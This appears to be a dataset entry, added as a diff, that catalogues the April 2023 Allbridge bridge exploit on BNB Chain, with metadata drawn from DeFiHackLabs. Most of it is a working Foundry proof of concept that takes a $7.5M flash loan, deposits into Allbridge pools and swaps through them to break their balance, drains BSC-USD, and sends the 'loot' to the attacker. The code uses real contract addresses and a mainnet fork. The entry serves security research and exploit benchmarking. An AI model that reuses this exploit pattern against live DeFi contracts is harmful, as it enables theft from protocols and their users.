@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230401_allbridge",
+  "slug": "allbridge_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Allbridge",
+  "attack_date": "2023-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [
+    "bridgeexploit"
+  ],
+  "aliases": [],
+  "description": "Allbridge - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BeosinAlert/status/1642372700726505473\n// @Tx\n// https://bscscan.com/tx/0x7ff1364c3b3b296b411965339ed956da5d17058f3164425ce800d64f1aef8210\n\ninterface IPool {\n    function swap(\n        address fromToken,\n        address toToken,\n        uint256 fromAmount,\n        uint256 minimumToAmount,\n        address to,\n        uint256 deadline\n    ) external returns (uint256 actualToAmount, uint256 haircut);\n\n    function deposit(\n        uint256 amount\n    ) external;\n}\n\ninterface IPool2 {\n    function deposit(\n        uint256 amount\n    ) external;\n    function withdraw(\n        uint256 amountLp\n    ) external;\n}\n\ninterface IBridge {\n    function swap(uint256 amount, bytes32 token, bytes32 receiveToken, address recipient) external;\n}\n\ncontract ContractTest is Test {\n    function setUp() external {\n        vm.createSelectFork(\"bsc\", 26_982_067);\n    }\n\n    function test_exploit() external {\n        Exploit exploit = new Exploit();\n        exploit.run();\n    }\n}\n\ncontract Exploit {\n    IPancakePair pancakeSwap = IPancakePair(0x7EFaEf62fDdCCa950418312c6C91Aef321375A00);\n    IERC20 BUSD = IERC20(0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56);\n    IERC20 BSC_USD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IPool pool_0x312B = IPool(0x312Bc7eAAF93f1C60Dc5AfC115FcCDE161055fb0);\n    IPool2 pool_0x179a = IPool2(0x179aaD597399B9ae078acFE2B746C09117799ca0);\n    IPool2 pool_0xb19c = IPool2(0xB19Cd6AB3890f18B662904fd7a40C003703d2554);\n    IBridge bridge = IBridge(0x7E6c2522fEE4E74A0182B9C6159048361BC3260A);\n\n    function run() external {\n        console.log(\"hacker BUSD bal before attack is       \", BUSD.balanceOf(tx.origin));\n\n        // The attacker flashloans $7.5M of BUSD\n        pancakeSwap.swap(0, 7_500_000e18, address(this), \"Gimme da loot\");\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        // Swaps $2M BUSD for $2M $BSC-USD in pool_0x312B\n        BUSD.approve(address(pool_0x312B), type(uint256).max);\n        BSC_USD.approve(address(pool_0x312B), type(uint256).max);\n\n        pool_0x312B.swap(address(BUSD), address(BSC_USD), 2_003_300e18, 1, address(this), block.timestamp + 100 seconds);\n\n        // Then deposits $5M BUSD into pool 0x179a\n        BUSD.approve(address(pool_0x179a), type(uint256).max);\n        pool_0x179a.deposit(5_000_000e18);\n\n        // Swap BUSD to BSC_USD\n        pool_0x312B.swap(address(BUSD), address(BSC_USD), 496_700e18, 1, address(this), block.timestamp + 100 seconds);\n\n        // Deposit $2 mil into pool_0xb19c\n        BSC_USD.approve(address(pool_0xb19c), type(uint256).max);\n        pool_0xb19c.deposit(2_000_000e18);\n\n        /*\n         The attacker then swaps $500K BSC-USD for $BUSD \n        in Allbridge's Bridge contract, resulting in a high \n        dividend for the previous liquidity deposit.\n        */\n\n        bytes32 bsc_usd = 0x00000000000000000000000055d398326f99059ff775485246999027b3197955;\n        bytes32 busd = 0x000000000000000000000000e9e7cea3dedca5984780bafc599bd69add087d56;\n\n        uint256 BSC_USD_bal = BSC_USD.balanceOf(address(this));\n        bridge.swap(BSC_USD_bal, bsc_usd, busd, address(this));\n\n        /*\n         The BUSD liquidity in 0x179a is then removed, \n        at which point the liquidity balance within \n        the 0x179a pool is broken.\n        */\n\n        pool_0x179a.withdraw(4_830_262_616);\n\n        /*\n         The attacker was then able to swap out $790,000 \n        of BSC-USD from Bridge using only $40,000 of BUSD.\n        */\n\n        bridge.swap(40_000e18, busd, bsc_usd, address(this));\n\n        // Withdraw from pool_0xb19c\n        pool_0xb19c.withdraw(1_993_728_530);\n\n        // Swap BSC_USD to BUSD in pool_0x312B\n        BSC_USD_bal = BSC_USD.balanceOf(address(this));\n        pool_0x312B.swap(address(BSC_USD), address(BUSD), BSC_USD_bal, 1, address(this), block.timestamp + 100 seconds);\n\n        // Repay flashloan\n        BUSD.transfer(address(pancakeSwap), 7_522_500e18);\n\n        // Transfer loot to attacker\n        BUSD.transfer(tx.origin, BUSD.balanceOf(address(this)));\n\n        console.log(\"hacker BUSD bal after attack is        \", BUSD.balanceOf(tx.origin));\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-04/Allbridge_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://bscscan.com/tx/0x7ff1364c3b3b296b411965339ed956da5d17058f3164425ce800d64f1aef8210",
+      "https://twitter.com/BeosinAlert/status/1642372700726505473"
+    ]
+  }
+}
